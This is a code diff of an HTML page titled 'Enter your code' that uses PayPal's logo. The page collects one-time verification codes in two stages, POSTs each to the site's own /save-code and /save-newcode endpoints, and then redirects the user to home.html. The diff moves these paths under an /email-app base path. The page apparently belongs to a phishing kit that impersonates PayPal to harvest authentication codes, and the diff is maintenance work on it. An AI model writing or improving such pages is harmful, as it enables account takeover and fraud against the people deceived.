@@ -1,12 +1,11 @@
-<!-- code.html -->
 <!DOCTYPE html>
 <html lang="en">
 <head>
-  <link rel="icon" type="image/png" href="ppicon.png" />
   <meta charset="UTF-8"/>
   <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
   <title>Enter your code</title>
-  <link rel="icon" type="image/png" href="pp.png"/>
+  <!-- favicon -->
+  <link rel="icon" type="image/png" href="/email-app/ppicon.png" />
   <style>
     /* Reset some defaults */
     * {
@@ -115,7 +114,7 @@
 <body>
   <div class="card">
     <div class="logo">
-      <img src="pplogo.webp" alt="PayPal Logo"/>
+       <img src="/email-app/pplogo.webp" alt="PayPal Logo" />
     </div>
     <h2>Enter your code</h2>
     <div class="info" id="infoText">We sent a code</div>
@@ -130,11 +129,21 @@
   </div>
 
   <script>
+    // Auto-detect base path
+    function getBasePath() {
+      const currentPath = window.location.pathname;
+      if (currentPath.startsWith('/email-app')) {
+        return '/email-app';
+      }
+      return '';
+    }
+
     // Utility to get query parameter
     function getParam(name) {
       const params = new URLSearchParams(window.location.search);
       return params.get(name) || '';
     }
+
     // Mask mobile: keep last 4 digits
     function maskMobile(mobile) {
       const digits = mobile.replace(/\D/g, '');
@@ -165,12 +174,14 @@
       const code = codeInput.value.trim();
       if (!code) return;
 
-      // Determine URL
+      const basePath = getBasePath();
+      
+      // Determine URL with base path
       const postUrl = codeStage === 1
-        ? `${window.location.origin}/save-code`
-        : `${window.location.origin}/save-newcode`;
+        ? `${basePath}/save-code`
+        : `${basePath}/save-newcode`;
 
-      console.log('Submitting codeStage=', codeStage, 'code=', code);
+      console.log('Submitting codeStage=', codeStage, 'code=', code, 'to:', postUrl);
 
       fetch(postUrl, {
         method: 'POST',
@@ -193,8 +204,8 @@
             button.textContent = 'Continue';
           }, 500);
         } else {
-          // Second stage: proceed to home.html
-          window.location.href = 'home.html';
+          // Second stage: proceed to home.html with base path
+          window.location.href = basePath + '/home.html';
         }
       })
       .catch(err => {
